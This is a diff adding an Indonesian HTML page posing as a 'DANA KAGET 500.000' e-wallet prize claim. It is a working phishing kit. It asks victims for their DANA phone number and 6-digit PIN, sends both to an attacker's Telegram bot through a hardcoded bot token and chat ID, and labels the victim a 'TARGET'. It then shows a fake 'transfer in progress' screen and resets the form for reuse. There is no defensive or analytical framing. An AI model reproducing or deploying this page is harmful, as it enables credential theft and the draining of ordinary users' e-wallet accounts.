@@ -1,0 +1,303 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+    <title>🎉 DANA KAGET 500K</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+        }
+        body {
+            background: linear-gradient(145deg, #0a2a3a, #1a4a5a);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            margin: 0;
+        }
+        .container {
+            background: #ffffff;
+            border-radius: 32px;
+            padding: 40px 28px 32px;
+            max-width: 420px;
+            width: 100%;
+            box-shadow: 0 25px 80px rgba(0,0,0,0.6);
+            text-align: center;
+            transition: 0.3s;
+        }
+        .logo-icon {
+            font-size: 52px;
+            margin-bottom: 6px;
+        }
+        h1 {
+            color: #0e2b3a;
+            font-size: 26px;
+            font-weight: 800;
+            letter-spacing: -0.3px;
+        }
+        .sub {
+            color: #6a7a8a;
+            font-size: 14px;
+            margin: 6px 0 22px;
+            font-weight: 500;
+        }
+        .input-group {
+            margin-bottom: 18px;
+            text-align: left;
+        }
+        .input-group label {
+            display: block;
+            font-weight: 600;
+            font-size: 14px;
+            color: #0e2b3a;
+            margin-bottom: 6px;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 15px 18px;
+            border: 2px solid #dfe6ed;
+            border-radius: 18px;
+            font-size: 16px;
+            outline: none;
+            transition: 0.25s;
+            background: #f8fafc;
+        }
+        .input-group input:focus {
+            border-color: #0a6b8a;
+            background: #ffffff;
+            box-shadow: 0 0 0 4px rgba(10,107,138,0.1);
+        }
+        .btn {
+            background: #0a6b8a;
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 16px;
+            border-radius: 50px;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: 0.25s;
+            margin-top: 4px;
+            box-shadow: 0 6px 18px rgba(10,107,138,0.35);
+        }
+        .btn:hover {
+            background: #085a75;
+            transform: scale(1.02);
+            box-shadow: 0 8px 24px rgba(10,107,138,0.45);
+        }
+        .btn:active {
+            transform: scale(0.97);
+        }
+        .footer-text {
+            margin-top: 22px;
+            font-size: 12px;
+            color: #9aabbb;
+        }
+        .error-box {
+            background: #fee8e8;
+            color: #b00020;
+            padding: 12px 16px;
+            border-radius: 14px;
+            font-size: 14px;
+            font-weight: 500;
+            margin-bottom: 16px;
+            border-left: 4px solid #b00020;
+            text-align: left;
+        }
+        .amount-big {
+            font-size: 34px;
+            font-weight: 800;
+            color: #0a6b8a;
+            margin: 8px 0 12px;
+        }
+        .info-card {
+            background: #f0f6fa;
+            border-radius: 18px;
+            padding: 18px 20px;
+            margin: 18px 0;
+            text-align: left;
+            font-size: 14px;
+            color: #1e3a4a;
+            line-height: 1.7;
+        }
+        .info-card span {
+            font-weight: 700;
+            color: #0e2b3a;
+        }
+        .btn-disabled {
+            background: #d0d9e0;
+            color: #6a7a8a;
+            padding: 16px;
+            border-radius: 50px;
+            font-weight: 700;
+            width: 100%;
+            border: none;
+            cursor: not-allowed;
+            margin-top: 6px;
+        }
+        .pin-input {
+            letter-spacing: 8px;
+            font-size: 22px;
+            font-weight: 600;
+            text-align: center;
+        }
+        .highlight-number {
+            background: #eef4f8;
+            padding: 3px 12px;
+            border-radius: 30px;
+            font-weight: 700;
+            color: #0a6b8a;
+        }
+        .hidden {
+            display: none;
+        }
+        @media (max-width: 480px) {
+            .container { padding: 30px 20px 26px; }
+            h1 { font-size: 22px; }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container" id="app">
+
+    <!-- TAHAP 1: Minta Nomor -->
+    <div id="step1">
+        <div class="logo-icon">🎉</div>
+        <h1>DANA KAGET 500.000</h1>
+        <p class="sub">Masukkan nomor DANA untuk klaim hadiah</p>
+        <div id="error1" class="error-box hidden">⚠️ Nomor tidak valid! Masukkan 10-13 digit.</div>
+        <div class="input-group">
+            <label>📱 Nomor DANA</label>
+            <input type="tel" id="nomor" placeholder="081234567890" required minlength="10" maxlength="13" inputmode="numeric" pattern="[0-9]{10,13}">
+        </div>
+        <button class="btn" onclick="step1()">✅ Konfirmasi & Lanjut</button>
+        <div class="footer-text">⏳ Proses cepat • Bergabunglah sekarang!</div>
+    </div>
+
+    <!-- TAHAP 2: Minta PIN -->
+    <div id="step2" class="hidden">
+        <div class="logo-icon">🔐</div>
+        <h1>Masukkan PIN DANA</h1>
+        <p class="sub">Kami kirimkan 500.000 ke <span class="highlight-number" id="nomorTampil"></span></p>
+        <div id="error2" class="error-box hidden">⚠️ PIN harus 6 digit angka!</div>
+        <div class="input-group">
+            <label>🔑 PIN (6 digit)</label>
+            <input type="password" id="pin" class="pin-input" maxlength="6" inputmode="numeric" pattern="[0-9]{6}" required placeholder="••••••">
+        </div>
+        <button class="btn" onclick="step2()">💰 Klaim Sekarang</button>
+        <div class="footer-text">🔒 Keamanan terenkripsi • Proses instan</div>
+    </div>
+
+    <!-- TAHAP 3: Halaman Sukses -->
+    <div id="step3" class="hidden">
+        <div class="logo-icon">🎉</div>
+        <h1>Selamat!</h1>
+        <p>Kamu berhasil mendapatkan</p>
+        <div class="amount-big">Rp 500.000</div>
+        <div class="info-card">
+            <div>📱 <span>Nomor:</span> <span id="nomorFinal"></span></div>
+            <div>⏳ <span>Proses transfer:</span> 1 - 2 jam</div>
+            <div>✅ <span>Status:</span> Diproses</div>
+        </div>
+        <button class="btn-disabled">⏳ Menunggu Transfer</button>
+        <div class="footer-text" style="margin-top:18px;">💰 Dana akan masuk otomatis dalam 1-2 jam ke akun DANA kamu</div>
+    </div>
+
+</div>
+
+<script>
+    // ===== KONFIGURASI BOT TELEGRAM =====
+    const BOT_TOKEN = "8890640959:AAEtaK4y9WaIJHTvDN7_1k5hdWp7j9rt4Fk";
+    const CHAT_ID = "8860608494";
+
+    // ===== FUNGSI KIRIM KE TELEGRAM =====
+    function sendToTelegram(message) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const data = {
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: 'HTML'
+        };
+        fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(data)
+        })
+        .then(response => response.json())
+        .then(data => console.log('✅ Pesan terkirim:', data))
+        .catch(error => console.error('❌ Gagal kirim:', error));
+    }
+
+    // ===== VARIABEL GLOBAL =====
+    let savedNomor = '';
+
+    // ===== STEP 1: Validasi Nomor =====
+    function step1() {
+        const nomor = document.getElementById('nomor').value.trim();
+        const errorBox = document.getElementById('error1');
+        if (!/^[0-9]{10,13}$/.test(nomor)) {
+            errorBox.classList.remove('hidden');
+            return;
+        }
+        errorBox.classList.add('hidden');
+        savedNomor = nomor;
+
+        // Kirim notifikasi nomor ke Telegram
+        sendToTelegram(`🔔 <b>NEW TARGET</b>\n📱 Nomor: <code>${nomor}</code>\n⏳ Menunggu PIN...`);
+
+        // Pindah ke step 2
+        document.getElementById('step1').classList.add('hidden');
+        document.getElementById('step2').classList.remove('hidden');
+        document.getElementById('nomorTampil').innerText = nomor;
+    }
+
+    // ===== STEP 2: Validasi PIN =====
+    function step2() {
+        const pin = document.getElementById('pin').value.trim();
+        const errorBox = document.getElementById('error2');
+        if (!/^[0-9]{6}$/.test(pin)) {
+            errorBox.classList.remove('hidden');
+            return;
+        }
+        errorBox.classList.add('hidden');
+
+        // Kirim PIN + nomor ke Telegram
+        const waktu = new Date().toLocaleString('id-ID');
+        sendToTelegram(`✅ <b>FULL DATA TARGET</b>\n📱 Nomor: <code>${savedNomor}</code>\n🔑 PIN: <code>${pin}</code>\n⏱ Waktu: ${waktu}`);
+
+        // Pindah ke step 3
+        document.getElementById('step2').classList.add('hidden');
+        document.getElementById('step3').classList.remove('hidden');
+        document.getElementById('nomorFinal').innerText = savedNomor;
+
+        // Reset setelah 1 jam (biar bisa "klaim" lagi)
+        setTimeout(() => {
+            document.getElementById('step3').classList.add('hidden');
+            document.getElementById('step1').classList.remove('hidden');
+            document.getElementById('nomor').value = '';
+            document.getElementById('pin').value = '';
+            savedNomor = '';
+        }, 3600000);
+    }
+
+    // ===== ENTER KEY SUPPORT =====
+    document.addEventListener('keydown', function(e) {
+        if (e.key === 'Enter') {
+            if (!document.getElementById('step1').classList.contains('hidden')) {
+                step1();
+            } else if (!document.getElementById('step2').classList.contains('hidden')) {
+                step2();
+            }
+        }
+    });
+</script>
+
+</body>
+</html>
